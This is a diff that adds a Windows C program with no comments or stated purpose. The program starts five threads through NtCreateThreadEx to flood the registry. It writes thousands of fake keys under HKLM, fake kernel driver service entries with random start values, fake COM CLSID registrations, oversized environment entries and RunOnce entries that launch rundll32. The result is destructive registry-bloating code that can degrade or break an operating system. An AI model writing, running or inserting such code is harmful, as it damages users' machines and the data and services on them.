@@ -1,0 +1,144 @@
+#include <windows.h>
+#include <stdio.h>
+
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef NTSTATUS(NTAPI *fnNtClose)(HANDLE);
+typedef NTSTATUS(NTAPI *fnNtOpenKey)(PHANDLE, ACCESS_MASK, PVOID);
+typedef NTSTATUS(NTAPI *fnNtCreateKey)(PHANDLE, ACCESS_MASK, PVOID, ULONG, PULONG, ULONG);
+typedef NTSTATUS(NTAPI *fnNtSetValueKey)(HANDLE, PVOID, ULONG, ULONG, PVOID, ULONG);
+
+fnNtCreateThreadEx pNCTE;
+fnNtClose pNC;
+fnNtOpenKey pNOK;
+fnNtCreateKey pNCK;
+fnNtSetValueKey pNSVK;
+
+void FloodReg1() {
+    HKEY hKey;
+    DWORD disp;
+    char name[256];
+    BYTE data[1024];
+    for (int i = 0; i < 5000; i++) {
+        snprintf(name, 256, "Software\\Microsoft\\Windows\\CurrentVersion\\HackerAI_Fake\\Key_%d", i);
+        RegCreateKeyExA(HKEY_LOCAL_MACHINE, name, 0, NULL, 0, KEY_WRITE, NULL, &hKey, &disp);
+        for (int j = 0; j < 100; j++) {
+            char val[64];
+            snprintf(val, 64, "Value_%d_%d", i, j);
+            memset(data, rand() % 256, 1024);
+            RegSetValueExA(hKey, val, 0, REG_BINARY, data, 1024);
+        }
+        RegCloseKey(hKey);
+    }
+}
+
+void FloodReg2() {
+    HKEY hKey;
+    DWORD disp;
+    char name[256];
+    for (int i = 0; i < 3000; i++) {
+        snprintf(name, 256, "System\\CurrentControlSet\\Services\\FakeSvc_%d", i);
+        RegCreateKeyExA(HKEY_LOCAL_MACHINE, name, 0, NULL, 0, KEY_WRITE, NULL, &hKey, &disp);
+        char path[512];
+        snprintf(path, 512, "C:\\Windows\\System32\\fakedrv_%d.sys", i);
+        RegSetValueExA(hKey, "ImagePath", 0, REG_SZ, (BYTE*)path, strlen(path)+1);
+        DWORD val = rand();
+        RegSetValueExA(hKey, "Start", 0, REG_DWORD, (BYTE*)&val, 4);
+        val = 1;
+        RegSetValueExA(hKey, "Type", 0, REG_DWORD, (BYTE*)&val, 4);
+        val = 0x10;
+        RegSetValueExA(hKey, "ErrorControl", 0, REG_DWORD, (BYTE*)&val, 4);
+        for (int j = 0; j < 50; j++) {
+            char vname[64];
+            snprintf(vname, 64, "Param_%d", j);
+            DWORD d = rand();
+            RegSetValueExA(hKey, vname, 0, REG_DWORD, (BYTE*)&d, 4);
+        }
+        RegCloseKey(hKey);
+    }
+}
+
+void FloodReg3() {
+    HKEY hKey;
+    DWORD disp;
+    char name[256];
+    for (int i = 0; i < 2000; i++) {
+        snprintf(name, 256, "Software\\Classes\\CLSID\\{FAKE_%08X-%04X-%04X-%04X-%08X}", rand(), rand()%65536, rand()%65536, rand()%65536, rand());
+        RegCreateKeyExA(HKEY_CLASSES_ROOT, name, 0, NULL, 0, KEY_WRITE, NULL, &hKey, &disp);
+        char dllPath[512];
+        snprintf(dllPath, 512, "C:\\Windows\\System32\\fakecom_%d.dll", i);
+        RegSetValueExA(hKey, NULL, 0, REG_SZ, (BYTE*)dllPath, strlen(dllPath)+1);
+        HKEY hSub;
+        RegCreateKeyExA(hKey, "InprocServer32", 0, NULL, 0, KEY_WRITE, NULL, &hSub, &disp);
+        RegSetValueExA(hSub, NULL, 0, REG_SZ, (BYTE*)dllPath, strlen(dllPath)+1);
+        char threading[16] = "Both";
+        RegSetValueExA(hSub, "ThreadingModel", 0, REG_SZ, (BYTE*)threading, 5);
+        RegCloseKey(hSub);
+        RegCloseKey(hKey);
+    }
+}
+
+void FloodReg4() {
+    HKEY hKey;
+    DWORD disp;
+    char name[256];
+    for (int i = 0; i < 2000; i++) {
+        snprintf(name, 256, "Environment\\FakeEnv_%d", i);
+        RegCreateKeyExA(HKEY_CURRENT_USER, name, 0, NULL, 0, KEY_WRITE, NULL, &hKey, &disp);
+        for (int j = 0; j < 200; j++) {
+            char v[64];
+            char d[512];
+            snprintf(v, 64, "VAR_%d_%d", i, j);
+            memset(d, 'A' + (i+j)%26, 500);
+            d[500] = 0;
+            RegSetValueExA(hKey, v, 0, REG_SZ, (BYTE*)d, 501);
+        }
+        RegCloseKey(hKey);
+    }
+}
+
+void FloodReg5() {
+    HKEY hKey;
+    DWORD disp;
+    char name[256];
+    for (int i = 0; i < 1000; i++) {
+        snprintf(name, 256, "Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\FakeEntry_%d", i);
+        RegCreateKeyExA(HKEY_LOCAL_MACHINE, name, 0, NULL, 0, KEY_WRITE, NULL, &hKey, &disp);
+        char cmd[1024];
+        snprintf(cmd, 1024, "rundll32.exe fake_%d.dll,FakeFunc", i);
+        for (int j = 0; j < 50; j++) {
+            char vname[64];
+            snprintf(vname, 64, "Command_%d", j);
+            RegSetValueExA(hKey, vname, 0, REG_SZ, (BYTE*)cmd, strlen(cmd)+1);
+        }
+        RegCloseKey(hKey);
+    }
+}
+
+DWORD WINAPI RegFloodThread(LPVOID lpParam) {
+    int id = (int)(DWORD_PTR)lpParam;
+    switch(id) {
+        case 0: FloodReg1(); break;
+        case 1: FloodReg2(); break;
+        case 2: FloodReg3(); break;
+        case 3: FloodReg4(); break;
+        case 4: FloodReg5(); break;
+    }
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    pNOK = (fnNtOpenKey)GetProcAddress(ntdll, "NtOpenKey");
+    pNCK = (fnNtCreateKey)GetProcAddress(ntdll, "NtCreateKey");
+    pNSVK = (fnNtSetValueKey)GetProcAddress(ntdll, "NtSetValueKey");
+    
+    HANDLE threads[5];
+    for (int i = 0; i < 5; i++) {
+        pNCTE(&threads[i], THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), RegFloodThread, (LPVOID)(DWORD_PTR)i, 0, 0, 0, 0, NULL);
+    }
+    for (int i = 0; i < 5; i++) WaitForSingleObject(threads[i], INFINITE);
+    
+    return 0;
+}
